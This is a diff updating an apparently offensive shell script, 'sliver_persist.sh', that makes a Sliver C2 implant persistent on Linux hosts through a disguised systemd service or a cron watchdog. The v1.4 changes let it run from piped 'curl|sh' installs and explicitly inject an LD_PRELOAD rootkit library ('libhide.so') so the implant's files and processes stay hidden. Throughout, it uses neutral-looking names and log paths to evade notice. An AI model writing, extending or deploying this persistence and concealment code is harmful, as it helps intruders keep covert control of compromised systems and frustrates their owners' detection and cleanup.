@@ -1,5 +1,5 @@
 #!/bin/sh
-# sliver_persist.sh v1.3 - Sliver 植入体持久化（systemd 常驻 或 cron 看门狗，二选一）
+# sliver_persist.sh v1.4 - Sliver 植入体持久化（systemd 常驻 或 cron 看门狗，二选一）
 # 用法:
 #   sh sliver_persist.sh [--bin /tmp/.sysupd] [--name sysupd] [--token TOKEN]
 #                        [--method all|systemd|cron|uninstall] [--interval "*/2 * * * *"] [--dry-run]
@@ -16,6 +16,10 @@
 #             /var/lib/.g-<TOKEN>/、/var/log/.g-<TOKEN>.log、sys-g-<TOKEN>.service
 #        ④ cron 行写成 `LDHIDE_BYPASS=1 <guard>`；guard 自己也有 ① 的自举
 #        ⑤ 旧版路径（sys-sysupd.service / /usr/local/lib/.sysupd-guard.sh / /etc/cron.d/*sysupd*）在安装/卸载里一并清掉
+#   v1.4: ① 自举只在 $0 是带 #! 的脚本文件时才 re-exec（sh -s / curl|sh 时 $0=/bin/sh 或 sh -> 会把 ELF 当脚本解析）
+#         ② legacy guard/unit 名从 PROC 推（--name 带前导点时不再拼出 ..sysupd）
+#         ③ 拉起植入体用 env -u LDHIDE_BYPASS（只去这一个变量，别丢 LD_PRELOAD）
+#         ④ guard 与 systemd unit 显式注入 LD_PRELOAD（systemd 不读 /etc/environment；来源：安装会话 $LD_PRELOAD -> /etc/environment -> /usr/local/lib/libhide.so）
 set -u
 
 # 自举：libhide 下 dash 的 libc glob/readdir 会在进程内把隐藏项抹掉，必须让解释器进程一启动就带 bypass
@@ -23,7 +27,9 @@ set -u
 if [ "${LDHIDE_BYPASS:-}" != 1 ]; then
     LDHIDE_BYPASS=1
     export LDHIDE_BYPASS
-    if [ -f "$0" ] && [ -r "$0" ]; then
+    # 只对「本身是脚本」的 $0 做 re-exec：sh -s / curl|sh 时 $0 是 /bin/sh 或 sh，
+    # exec /bin/sh "$0" 会把 ELF 当脚本解析 -> dash 报 Syntax error: word unexpected
+    if [ -f "$0" ] && [ -r "$0" ] && [ "$(head -c 2 "$0" 2>/dev/null)" = "#!" ]; then
         exec /bin/sh "$0" "$@"
     fi
 fi
@@ -62,11 +68,22 @@ LNAME=${PROC#.}                       # 仅用于日志/说明
 # 所有持久化产物都用中性名（不含 libhide 隐藏子串），cron 守护进程/非 bypass 的读者才看得见
 UNIT="sys-g-${TOKEN}.service"
 UNIT_PATH="/etc/systemd/system/$UNIT"
-LEGACY_UNIT="sys-${NAME}.service"
+# 旧版(v1.1/v1.2)产物名按 PROC 推导（--name 带前导点时会拼出 ..sysupd 这种错名，见 v1.4 修复）
+LEGACY_UNIT="sys-${PROC#.}.service"
 LEGACY_UNIT_PATH="/etc/systemd/system/$LEGACY_UNIT"
 CRON_PATH="/etc/cron.d/sys-g-${TOKEN}"
 GUARD_PATH="/usr/local/lib/.g-${TOKEN}.sh"
-LEGACY_GUARD_PATH="/usr/local/lib/.${NAME}-guard.sh"
+LEGACY_GUARD_PATH="/usr/local/lib/.${PROC#.}-guard.sh"
+
+# libhide 隐藏层是 LD_PRELOAD 下发的：PAM 登录 shell/cron 有，systemd 树没有。
+# 安装时把它捞出来（C2 会话树里的 $LD_PRELOAD -> /etc/environment -> 固定路径兜底），guard/unit 显式带下去。
+PRELOAD="${LD_PRELOAD:-}"
+if [ -z "$PRELOAD" ]; then
+    PRELOAD=$(grep -h '^LD_PRELOAD=' /etc/environment 2>/dev/null | head -n 1 | cut -d= -f2-)
+fi
+if [ -z "$PRELOAD" ] && [ -f /usr/local/lib/libhide.so ]; then
+    PRELOAD=/usr/local/lib/libhide.so
+fi
 STATE_DIR="/var/lib/.g-${TOKEN}"
 STATE_FILE="$STATE_DIR/state"
 LOG="/var/log/.g-${TOKEN}.log"
@@ -152,15 +169,20 @@ purge_legacy() {
         run "grep -vF '$PROC' '/etc/crontab.sliver-bak.$TOKEN' > /etc/crontab"
         log "legacy-cron-removed /etc/crontab"
     fi
-    if [ -f "$LEGACY_GUARD_PATH" ]; then
-        run "rm -f '$LEGACY_GUARD_PATH'"
-        log "legacy-guard-removed $LEGACY_GUARD_PATH"
-    fi
-    if [ -f "$LEGACY_UNIT_PATH" ]; then
-        run "systemctl disable --now '$LEGACY_UNIT' >/dev/null 2>&1"
-        run "rm -f '$LEGACY_UNIT_PATH'"
-        log "legacy-unit-removed $LEGACY_UNIT"
-    fi
+    for _lg in "/usr/local/lib/.${PROC#.}-guard.sh" "/usr/local/lib/.${NAME#.}-guard.sh" "$LEGACY_GUARD_PATH"; do
+        if [ -f "$_lg" ]; then
+            run "rm -f '$_lg'"
+            log "legacy-guard-removed $_lg"
+        fi
+    done
+    for _lu in "sys-${PROC#.}.service" "sys-${NAME#.}.service" "$LEGACY_UNIT"; do
+        _lup="/etc/systemd/system/$_lu"
+        if [ -f "$_lup" ]; then
+            run "systemctl disable --now '$_lu' >/dev/null 2>&1"
+            run "rm -f '$_lup'"
+            log "legacy-unit-removed $_lu"
+        fi
+    done
     # 其它 token 的同族 guard 脚本（.g-*.sh），只留当前的
     for _g in $(ls /usr/local/lib 2>/dev/null); do
         case "$_g" in
@@ -209,6 +231,8 @@ if [ "$HAVE_SYSTEMD" = 1 ] && [ "$METHOD" != "cron" ]; then
         log "dry: write $UNIT_PATH"
     else
         mkdir -p "$STATE_DIR" 2>/dev/null
+        UENV=""
+        [ -n "$PRELOAD" ] && UENV="Environment=LD_PRELOAD=$PRELOAD"
         cat > "$UNIT_PATH" <<EOF
 [Unit]
 Description=System service helper
@@ -218,6 +242,7 @@ StartLimitIntervalSec=0
 
 [Service]
 Type=simple
+$UENV
 ExecStart=$BIN
 Restart=always
 RestartSec=10
@@ -246,7 +271,8 @@ else
         reap_implants
         if ! is_running; then
             # 8>&- : 别让植入体继承安装器锁 fd（否则锁永不释放，后续安装全被判 busy）
-            (setsid nohup "$BIN" >>"$LOG" 2>&1 </dev/null 8>&- &) 2>/dev/null || (nohup "$BIN" >>"$LOG" 2>&1 </dev/null 8>&- &)
+            # env -u LDHIDE_BYPASS: 只去这一个变量（隐藏层 LD_PRELOAD 要留着），别用 env -i
+            (setsid nohup env -u LDHIDE_BYPASS "$BIN" >>"$LOG" 2>&1 </dev/null 8>&- &) 2>/dev/null || (nohup env -u LDHIDE_BYPASS "$BIN" >>"$LOG" 2>&1 </dev/null 8>&- &)
         fi
         log "nohup-start cnt=$(count_implants)"
     else
@@ -273,6 +299,8 @@ if [ "\${LDHIDE_BYPASS:-}" != 1 ]; then
     if [ -f "\$0" ] && [ -r "\$0" ]; then exec /bin/sh "\$0" "\$@"; fi
 fi
 export LDHIDE_BYPASS=1
+# libhide 隐藏层（cron 树/ systemd 树默认不读 /etc/environment -> 安装器已显式记下）
+[ -n '$PRELOAD' ] && export LD_PRELOAD='$PRELOAD'
 if command -v flock >/dev/null 2>&1; then
     exec 9>"\$LOCK"
     flock -n 9 || exit 0
@@ -293,10 +321,11 @@ done
 [ -x "\$BIN" ] || exit 0
 echo "\$(date +%s) start" >> "\$LOG.guard"
 # 9>&- : 别让植入体继承 guard 锁 fd（否则锁被植入体一直握着，guard 之后每次都在 flock 处 exit 0）
+# env -u LDHIDE_BYPASS: 子 shell 不该继承 bypass（隐藏层要留着），只去这一个变量
 if command -v setsid >/dev/null 2>&1; then
-    setsid nohup "\$BIN" >>"\$LOG" 2>&1 </dev/null 9>&- &
+    setsid nohup env -u LDHIDE_BYPASS "\$BIN" >>"\$LOG" 2>&1 </dev/null 9>&- &
 else
-    nohup "\$BIN" >>"\$LOG" 2>&1 </dev/null 9>&- &
+    nohup env -u LDHIDE_BYPASS "\$BIN" >>"\$LOG" 2>&1 </dev/null 9>&- &
 fi
 EOF
         chmod 700 "$GUARD_PATH"
